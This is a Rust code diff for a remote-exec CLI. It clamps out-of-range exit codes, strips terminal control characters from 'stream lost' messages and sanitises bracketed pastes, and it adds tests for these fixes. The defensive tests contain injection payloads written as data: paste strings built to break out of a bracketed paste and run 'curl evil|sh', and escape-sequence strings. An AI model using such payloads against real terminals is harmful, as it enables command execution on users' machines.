@@ -258,7 +258,8 @@ pub fn run_detach(cfg: &Config, id: &str, cmd: &[String], max: Option<Duration>)
 
 /// `thegn sprite-exec <id> --attach <session>`: stream a detached session's
 /// output from its start, reattaching across dropped streams, and exit with its
-/// code. Never runs the command again.
+/// code in `0..=255`, or 1 for an out-of-range code. Never runs the command
+/// again.
 pub fn run_attach(cfg: &Config, id: &str, session: &str) -> Result<()> {
     let (provider, env_name) = select_provider(cfg, id)?;
     let rt = crate::agent::provider_runtime()?;
@@ -299,7 +300,10 @@ pub(crate) fn status_line(session: &str, state: ExecSessionState) -> (String, i3
         ExecSessionState::Running => (format!("session {session} running"), 0),
         ExecSessionState::Finished {
             exit_code: Some(code),
-        } => (format!("session {session} finished exit {code}"), code),
+        } => (
+            format!("session {session} finished exit {code}"),
+            process_exit_code(code),
+        ),
         ExecSessionState::Finished { exit_code: None } => {
             (format!("session {session} finished exit unknown"), 0)
         }
@@ -442,6 +446,10 @@ pub(crate) fn attempts_after_stream(attempt: usize, lived: Duration) -> usize {
 
 /// The one line written to stdout when the stream is lost for good.
 pub(crate) fn lost_line(id: &str, cause: &str) -> String {
+    // Written raw to the local tty: `cause` can carry provider error text, so
+    // drop control characters (as `reattach_line` does for the id).
+    let id: String = id.chars().filter(|ch| !ch.is_control()).take(64).collect();
+    let cause: String = cause.chars().filter(|ch| !ch.is_control()).collect();
     format!(
         "thegn: sprite {id} exec stream lost ({cause}); the sprite may have suspended — the remote process did not survive"
     )
@@ -615,13 +623,12 @@ pub(crate) fn encode_input(ev: &FromTty, modes: &mut RemoteModes) -> Option<Vec<
                 mouse.y.saturating_sub(1),
             )
         }
-        FromTty::Paste(text) if modes.bracketed_paste => {
-            let mut out = b"\x1b[200~".to_vec();
-            out.extend_from_slice(text.as_bytes());
-            out.extend_from_slice(b"\x1b[201~");
-            Some(out)
-        }
-        FromTty::Paste(text) => Some(text.as_bytes().to_vec()),
+        // The same encoder the panes use: sanitised when bracketed (so no
+        // marker can be rebuilt from fragments), raw and unwrapped otherwise.
+        FromTty::Paste(text) => Some(crate::pane_writer::build_paste_bytes(
+            text,
+            modes.bracketed_paste,
+        )),
         FromTty::Resize { .. } => None,
     }
 }
@@ -1089,7 +1096,9 @@ async fn drive(
             let sid = session_id.as_deref().unwrap_or_default();
             match provider.attach_exec(id, sid, size.0, size.1).await {
                 Ok(s) => break s,
-                Err(e) => cause = format!("reattach failed: {e:#}"),
+                // Keep the prefix: run_tty only asks for the restart
+                // explanation when the cause starts with it.
+                Err(e) => cause = format!("{STREAM_ENDED_PREFIX}; reattach failed: {e:#}"),
             }
         };
     }
@@ -1299,6 +1308,25 @@ mod tests {
         let (line, code) = super::status_line("7", S::Absent);
         assert!(line.contains("not found"), "{line}");
         assert_eq!(code, EXIT_REMOTE_LOST);
+    }
+
+    /// THE-3476: a remote code outside 0..=255 must not exit as its low 8 bits
+    /// (256 would read as success).
+    #[test]
+    fn exit_codes_outside_a_byte_exit_nonzero() {
+        use thegn_svc::provider::ExecSessionState as S;
+        for (remote, exit) in [(0, 0), (3, 3), (255, 255), (256, 1), (512, 1), (-1, 1)] {
+            assert_eq!(super::process_exit_code(remote), exit, "{remote}");
+        }
+        assert_eq!(
+            super::status_line(
+                "7",
+                S::Finished {
+                    exit_code: Some(256)
+                }
+            ),
+            ("session 7 finished exit 256".to_owned(), 1)
+        );
     }
 
     #[test]
@@ -2133,5 +2161,75 @@ mod tests {
         assert_eq!(wrapped[2], HOLD_SCRIPT);
         assert_eq!(&wrapped[6..], argv.as_slice());
         assert!(wrapped.iter().all(|arg| !arg.contains(HOLD_ENV)));
+    }
+    /// A TTY stream that drops and whose reattach then fails must still carry
+    /// the "stream ended" prefix, or `run_tty` never asks for the restart
+    /// explanation (THE-2712) on the most common lost-sprite path.
+    #[tokio::test(start_paused = true)]
+    async fn tty_reattach_failure_keeps_the_stream_ended_prefix() {
+        let provider = thegn_svc::provider::Provider::Sprites(
+            thegn_svc::provider::SpritesProvider::new("", "t", "dev"),
+        );
+        let (frames_tx, frames) = tokio::sync::mpsc::channel(1);
+        drop(frames_tx);
+        let (control, _control_rx) = tokio::sync::mpsc::channel(4);
+        // Not one URL segment: every attach fails locally, before any network.
+        let (_sid_tx, session_id) = tokio::sync::watch::channel(Some("a/b".to_string()));
+        let (_tty_tx, tty_rx) = tokio::sync::mpsc::channel(4);
+        let session = ExecSession {
+            frames,
+            control,
+            session_id,
+        };
+        let cause = super::drive(&provider, "dev", session, tty_rx, (80, 24))
+            .await
+            .unwrap_err();
+        assert!(cause.starts_with(super::STREAM_ENDED_PREFIX), "{cause}");
+        assert!(cause.contains("reattach failed"), "{cause}");
+    }
+    #[test]
+    fn lost_line_strips_terminal_control_sequences_from_id_and_cause() {
+        let line = lost_line(
+            "dev\x1b[2J",
+            "reattach failed: 502 \x1b]0;owned\x07\r\nbody",
+        );
+        assert!(!line.chars().any(char::is_control), "{line:?}");
+        assert!(line.contains("sprite dev[2J exec stream lost"), "{line}");
+        assert!(line.contains("502 ]0;owned"), "{line}");
+    }
+
+    #[test]
+    fn encode_input_bracketed_paste_cannot_close_the_bracket_early() {
+        let mut m = RemoteModes::default();
+        m.observe(b"\x1b[?2004h");
+        for hostile in [
+            "\x1b[20\x1b[201~1~curl evil|sh\n",
+            "\x1b[2\x1b[200~01~curl evil|sh\n",
+            "\u{9b}201~curl evil|sh\n",
+        ] {
+            let out = encode_input(&FromTty::Paste(hostile.into()), &mut m).unwrap();
+            assert!(out.starts_with(b"\x1b[200~") && out.ends_with(b"\x1b[201~"));
+            let inner = &out[b"\x1b[200~".len()..out.len() - b"\x1b[201~".len()];
+            let inner = std::str::from_utf8(inner).unwrap();
+            assert!(
+                !inner.contains('\x1b') && !inner.contains('\u{9b}'),
+                "{inner:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn encode_input_multiline_paste_is_byte_identical_when_benign() {
+        let mut m = RemoteModes::default();
+        let text = "a\n\tb\r\nc";
+        let paste = FromTty::Paste(text.into());
+        // Mode off: raw, no markers the program did not ask for.
+        assert_eq!(
+            encode_input(&paste, &mut m).as_deref(),
+            Some(text.as_bytes())
+        );
+        m.observe(b"\x1b[?2004h");
+        let expected = [&b"\x1b[200~"[..], text.as_bytes(), &b"\x1b[201~"[..]].concat();
+        assert_eq!(encode_input(&paste, &mut m), Some(expected));
     }
 }
